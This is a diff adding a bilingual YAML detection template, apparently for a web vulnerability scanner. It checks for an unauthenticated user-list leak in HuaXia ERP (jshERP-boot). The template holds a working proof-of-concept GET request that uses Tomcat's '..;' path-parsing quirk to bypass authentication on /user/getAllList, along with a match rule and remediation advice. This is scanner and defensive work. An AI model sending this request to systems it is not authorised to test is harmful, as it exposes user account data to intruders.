@@ -1,0 +1,61 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-jsherp-getalllist-info-leak
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/jshERP-boot/platformConfig/getPlatform/..;/..;/..;/jshERP-boot/user/getAllList'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 借 platformConfig 的 ..; Tomcat URL 特性绕过鉴权，未授权拉取全部用户列表
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '"userName"'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: '8.6'
+Fingerprint: 华夏ERP
+Lang: [java]
+Tags: [info-leak, auth-bypass]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华夏 ERP jshERP-boot getAllList 未授权用户信息泄露
+    Description: |
+      华夏 ERP（jshERP-boot）V3.3 的鉴权拦截器未覆盖 /user/getAllList，
+      且 platformConfig/getPlatform 后可接 ..; 利用 Tomcat URL 解析差异绕过过滤，
+      未授权拉取全部用户列表（含账号等敏感字段）。
+      判定依据（JSON 结构特征）：只有响应为含 "userName" 字段的用户列表 JSON 才判定泄露，
+      登录页/错误页不会返回该结构。误报率中等。
+      已知边界：仅适用 Tomcat 部署（依赖 ..; 解析特性）。
+    Solution: |
+      升级 jshERP 官方修复版本；鉴权拦截器覆盖全部 /user/ 接口。
+  en:
+    Name: HuaXia ERP jshERP-boot getAllList Unauthenticated User Disclosure
+    Description: |
+      In HuaXia ERP (jshERP-boot) V3.3 the auth interceptor misses /user/getAllList, and the ..;
+      Tomcat URL parsing trick after platformConfig/getPlatform bypasses filters, exposing the full
+      user list with sensitive fields.
+      Detection (JSON structure): a hit requires a user-list JSON containing the "userName" field;
+      login or error pages never return it. Moderate confidence.
+      Known limits: Tomcat deployments only (relies on the ..; parsing behavior).
+    Solution: |
+      Upgrade jshERP; make the auth interceptor cover all /user/ endpoints.
